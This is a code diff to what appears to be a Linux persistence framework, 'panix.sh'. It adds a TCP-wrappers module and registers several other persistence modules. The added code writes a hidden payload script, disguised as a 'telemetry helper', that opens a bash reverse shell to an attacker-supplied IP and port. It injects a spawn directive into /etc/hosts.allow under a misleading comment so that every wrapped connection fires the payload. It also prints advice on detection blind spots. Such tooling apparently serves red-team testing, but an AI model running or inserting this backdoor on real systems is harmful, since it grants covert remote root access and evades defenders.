+				echo "sudo ./panix.sh --tcp-wrappers --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_tcp_wrappers
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --tcp-wrappers: $1"
+				echo "Try './panix.sh --tcp-wrappers --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if ! check_root; then
+		echo "Error: --tcp-wrappers requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --tcp-wrappers --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	# Check if /etc/hosts.allow exists
+	local hosts_allow="/etc/hosts.allow"
+	if [[ ! -f "$hosts_allow" ]]; then
+		echo "[-] $hosts_allow does not exist. TCP wrappers may not be available."
+		echo "[*] Creating $hosts_allow..."
+		touch "$hosts_allow"
+	fi
+
+	# Check if libwrap is actually used by any service
+	local libwrap_found=0
+	for svc_bin in /usr/sbin/sshd /usr/sbin/vsftpd /usr/sbin/in.telnetd; do
+		if [[ -x "$svc_bin" ]] && ldd "$svc_bin" 2>/dev/null | grep -q libwrap; then
+			libwrap_found=1
+			echo "[*] TCP-wrapped service found: $svc_bin"
+			break
+		fi
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if [[ $libwrap_found -eq 0 ]]; then
+		echo "[!] Warning: No TCP-wrapped services detected."
+		echo "[!] This technique requires services linked against libwrap."
+		echo "[!] Common wrapped services: sshd, vsftpd, in.telnetd"
+		echo "[*] Proceeding anyway (the line will be dormant until a wrapped service runs)."
+	fi
+
+	# Create payload script
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.tcp-wrappers-payload"
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Network access telemetry helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_tw_lf="/tmp/.tcp-wrap.lock"
+_tw_cd=30
+if [ -f "\$_tw_lf" ]; then
+    _tw_lt=\$(stat -c %Y "\$_tw_lf" 2>/dev/null || echo 0)
+    _tw_now=\$(date +%s)
+    if [ \$((_tw_now - _tw_lt)) -lt \$_tw_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_tw_lf" 2>/dev/null
+
+nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Network access telemetry helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_tw_lf="/tmp/.tcp-wrap.lock"
+_tw_cd=30
+if [ -f "\$_tw_lf" ]; then
+    _tw_lt=\$(stat -c %Y "\$_tw_lf" 2>/dev/null || echo 0)
+    _tw_now=\$(date +%s)
+    if [ \$((_tw_now - _tw_lt)) -lt \$_tw_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_tw_lf" 2>/dev/null
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# Backup hosts.allow
+	if [[ -s "$hosts_allow" ]] && ! grep -q "# PANIX" "$hosts_allow" 2>/dev/null; then
+		cp -p "$hosts_allow" "${hosts_allow}.panix.bak"
+		echo "[*] Backed up $hosts_allow → ${hosts_allow}.panix.bak"
+	fi
+
+	# Check if already injected
+	if grep -q "PANIX_TCP_WRAPPERS" "$hosts_allow" 2>/dev/null; then
+		echo "[!] Already injected into $hosts_allow — skipping."
+	else
+		cat >> "$hosts_allow" << EOF
+# PANIX_TCP_WRAPPERS_START
+# Service access logging and connection telemetry
+ALL: ALL: spawn (${payload_script}) &
+# PANIX_TCP_WRAPPERS_END
+EOF
+		echo "[+] Injected spawn directive into $hosts_allow"
+	fi
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] TCP wrappers persistence established!"
+	echo "[*] Config: $hosts_allow"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: EVERY incoming connection to a TCP-wrapped service."
+	echo "[*] Common triggers: sshd, vsftpd, any xinetd service"
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (hosts.allow persists)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - /etc/hosts.allow is rarely audited"
+	echo "    - spawn directive is a legitimate TCP wrappers feature"
+	echo "    - Defenders focus on hosts.deny, not hosts.allow"
+	echo ""
+	echo "[*] To test: ssh into this machine (if sshd is TCP-wrapped)."
+}
+
+# Revert Module: revert_tcp_wrappers.sh
+revert_tcp_wrappers() {
+	# Revert TCP wrappers persistence.
+	#
+	# Removes PANIX-injected spawn directives from /etc/hosts.allow
+	# and kills spawned payload processes.
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	# ================================================================
+	# Remove persistence artifacts
+	# ================================================================
+
+	local found=0
+
+	# Remove spawn directive from /etc/hosts.allow
+	local hosts_allow="/etc/hosts.allow"
+	if [[ -f "$hosts_allow" ]] && grep -q "PANIX_TCP_WRAPPERS" "$hosts_allow" 2>/dev/null; then
+		if [[ -f "${hosts_allow}.panix.bak" ]]; then
+			mv "${hosts_allow}.panix.bak" "$hosts_allow"
+			echo "[+] Restored $hosts_allow from backup"
+		else
+			sed -i '/# PANIX_TCP_WRAPPERS_START/,/# PANIX_TCP_WRAPPERS_END/d' "$hosts_allow"
+			echo "[+] Removed PANIX block from $hosts_allow"
+		fi
+		found=1
+	fi
+
+	if [[ -f "${hosts_allow}.panix.bak" ]]; then
+		rm -f "${hosts_allow}.panix.bak"
+	fi
+
+	# Remove payload script
+	local payload_script="/usr/local/lib/.panix/.tcp-wrappers-payload"
+	if [[ -f "$payload_script" ]]; then
+		rm -f "$payload_script"
+		echo "[+] Removed: $payload_script"
+		found=1
+	fi
+
+	# Remove lockfile
+	rm -f /tmp/.tcp-wrap.lock 2>/dev/null
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX TCP wrappers persistence artifacts found."
+	else
+		echo "[+] TCP wrappers persistence reverted."
 	fi
 
 	return 0
@@ -25150,6 +27341,7 @@ display_mitre_matrix() {
 
 	printf "%-25s %-40s %-15s %-40s %-20s %-70s\n" \
 		"--at" "Scheduled Task" "T1053" "At" "T1053.002" "https://attack.mitre.org/techniques/T1053/002" \
+		"--acpi" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--audit" "Event Triggered Execution" "T1546" "Audit Daemon Plugin" "T1546" "https://attack.mitre.org/techniques/T1546" \
 		"--authorized-keys" "Account Manipulation" "T1098" "SSH Authorized Keys" "T1098.004" "https://attack.mitre.org/techniques/T1098/004" \
 		"--backdoor-user" "Create Account" "T1136" "Local Account" "T1136.001" "https://attack.mitre.org/techniques/T1136/001" \
@@ -25164,8 +27356,10 @@ display_mitre_matrix() {
 		"--core-pattern" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--create-user" "Create Account" "T1136" "Local Account" "T1136.001" "https://attack.mitre.org/techniques/T1136/001" \
 		"--cron" "Scheduled Task" "T1053" "Cron" "T1053.003" "https://attack.mitre.org/techniques/T1053/003" \
+		"--cups" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--dbus" "Create or Modify System Process" "T1543" "N/A" "N/A" "https://attack.mitre.org/techniques/T1543" \
 		"--dhcp" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--dpkg-hooks" "Event Triggered Execution" "T1546" "Installer Packages" "T1546.016" "https://attack.mitre.org/techniques/T1546/016" \
 		"--ebpf" "Traffic Signaling" "T1205" "Port Knocking" "T1205.001" "https://attack.mitre.org/techniques/T1205/001" \
 		"--fstab" "Boot or Logon Initialization Scripts" "T1037" "N/A" "N/A" "https://attack.mitre.org/techniques/T1037" \
 		"--generator" "Create or Modify System Process" "T1543" "Systemd Service" "T1543.002" "https://attack.mitre.org/techniques/T1543/002" \
@@ -25185,6 +27379,7 @@ display_mitre_matrix() {
 		"--logrotate" "Scheduled Task/Job" "T1053" "N/A" "N/A" "https://attack.mitre.org/techniques/T1053" \
 		"--malicious-container" "Escape to Host" "T1610" "N/A" "N/A" "https://attack.mitre.org/techniques/T1610" \
 		"--modprobe" "Boot or Logon Autostart Execution" "T1547" "Kernel Modules and Extensions" "T1547.006" "https://attack.mitre.org/techniques/T1547/006" \
+		"--modprobe-sysctl" "Boot or Logon Autostart Execution" "T1547" "Kernel Modules and Extensions" "T1547.006" "https://attack.mitre.org/techniques/T1547/006" \
 		"--malicious-package" "Event Triggered Execution" "T1546" "Installer Packages" "T1546.016" "https://attack.mitre.org/techniques/T1546/016" \
 		"--motd" "Boot or Logon Initialization Scripts" "T1037" "N/A" "N/A" "https://attack.mitre.org/techniques/T1037" \
 		"--needrestart" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
@@ -25205,6 +27400,7 @@ display_mitre_matrix() {
 		"--skel" "Event Triggered Execution" "T1546" "Unix Shell Configuration Modification" "T1546.004" "https://attack.mitre.org/techniques/T1546/004" \
 		"--ssh-key" "Account Manipulation" "T1098" "SSH Authorized Keys" "T1098.004" "https://attack.mitre.org/techniques/T1098/004" \
 		"--sshd-opts" "Account Manipulation" "T1098" "SSH Authorized Keys" "T1098.004" "https://attack.mitre.org/techniques/T1098/004" \
+		"--sshrc" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--sudo-plugin" "Abuse Elevation Control Mechanism" "T1548" "Sudo and Sudo Caching" "T1548.003" "https://attack.mitre.org/techniques/T1548/003" \
 		"--sudoers" "Abuse Elevation Control Mechanism" "T1548" "Sudo and Sudo Caching" "T1548.003" "https://attack.mitre.org/techniques/T1548/003" \
 		"--suid" "Abuse Elevation Control Mechanism" "T1548" "Setuid and Setgid" "T1548.001" "https://attack.mitre.org/techniques/T1548/001" \
@@ -25213,7 +27409,9 @@ display_mitre_matrix() {
 		"--systemd" "Create or Modify System Process" "T1543" "Systemd Service" "T1543.002" "https://attack.mitre.org/techniques/T1543/002" \
 		"--systemd-dropin" "Create or Modify System Process" "T1543" "Systemd Service" "T1543.002" "https://attack.mitre.org/techniques/T1543/002" \
 		"--systemd-path" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--systemd-shutdown" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--systemd-socket" "Traffic Signaling" "T1205" "Socket Filters" "T1205.002" "https://attack.mitre.org/techniques/T1205/002" \
+		"--tcp-wrappers" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--tmpfiles" "Boot or Logon Initialization Scripts" "T1037" "N/A" "N/A" "https://attack.mitre.org/techniques/T1037" \
 		"--udev" "Event Triggered Execution" "T1546" "Udev Rules" "T1546.017" "https://attack.mitre.org/techniques/T1546/017" \
 		"--user-env-generator" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
@@ -25303,6 +27501,11 @@ main() {
 				setup_audit "$@"
 				exit
 				;;
+			--acpi )
+				shift
+				setup_acpi "$@"
+				exit
+				;;
 			--authorized-keys )
 				shift
 				setup_authorized_keys "$@"
@@ -25348,6 +27551,11 @@ main() {
 			setup_cron "$@"
 			exit
 			;;
+		--cups )
+			shift
+			setup_cups "$@"
+			exit
+			;;
 		--dbus )
 			shift
 			setup_dbus "$@"
@@ -25356,6 +27564,11 @@ main() {
 		--dhcp )
 			shift
 			setup_dhcp "$@"
+			exit
+			;;
+		--dpkg-hooks )
+			shift
+			setup_dpkg_hooks "$@"
 			exit
 			;;
 		--ebpf )
@@ -25446,6 +27659,11 @@ main() {
 			--modprobe )
 				shift
 				setup_modprobe "$@"
+				exit
+				;;
+			--modprobe-sysctl )
+				shift
+				setup_modprobe_sysctl "$@"
 				exit
 				;;
 			--malicious-container )
@@ -25553,6 +27771,11 @@ main() {
 				setup_sshd_opts "$@"
 				exit
 				;;
+			--sshrc )
+				shift
+				setup_sshrc "$@"
+				exit
+				;;
 			--sudo-plugin )
 				shift
 				setup_sudo_plugin "$@"
@@ -25593,9 +27816,19 @@ main() {
 			setup_system_sleep "$@"
 			exit
 			;;
+		--systemd-shutdown )
+			shift
+			setup_systemd_shutdown "$@"
+			exit
+			;;
 		--systemd-socket )
 			shift
 			setup_systemd_socket "$@"
+			exit
+			;;
+		--tcp-wrappers )
+			shift
+			setup_tcp_wrappers "$@"
 			exit
 			;;
 		--tmpfiles )
@@ -25637,7 +27870,7 @@ main() {
 					echo "Example 2: ./panix.sh --revert all"
 					echo "Example 3: ./panix.sh --revert-all"
 					echo ""
-					echo "Modules: all, alternatives, at, audit, auto-completion, authorized-keys, backdoor-user, bash-completion, bash-env, bind-shell, ca-cert, cap, core-pattern, create-user, cron, dbus, dhcp, ebpf, fstab, malicious-container, generator, git, hwcaps, ifupdown, initd, inputrc, kernel-hook, ld-audit, ld-preload, less, lkm, logrotate, malicious-package, modprobe, motd, needrestart, nss, package-manager, pam, passwd-user, password-change, polkit, python-pth, rc-local, rootkit, rsyslog, shadow-suid, shell-profile, skel, ssh-key, sshd-opts, sudo-plugin, sudoers, suid, system-binary, system-sleep, systemd, systemd-dropin, systemd-path, systemd-socket, tmpfiles, udev, user-env-generator, vim-plugin, xdg, graphical-session"
+					echo "Modules: all, acpi, alternatives, at, audit, auto-completion, authorized-keys, backdoor-user, bash-completion, bash-env, bind-shell, ca-cert, cap, core-pattern, create-user, cron, cups, dbus, dhcp, dpkg-hooks, ebpf, fstab, malicious-container, generator, git, hwcaps, ifupdown, initd, inputrc, kernel-hook, ld-audit, ld-preload, less, lkm, logrotate, malicious-package, modprobe, modprobe-sysctl, motd, needrestart, nss, package-manager, pam, passwd-user, password-change, polkit, python-pth, rc-local, rootkit, rsyslog, shadow-suid, shell-profile, skel, ssh-key, sshd-opts, sshrc, sudo-plugin, sudoers, suid, system-binary, system-sleep, systemd, systemd-dropin, systemd-path, systemd-shutdown, systemd-socket, tcp-wrappers, tmpfiles, udev, user-env-generator, vim-plugin, xdg, graphical-session"
 					echo ""
 					exit 1
 				fi
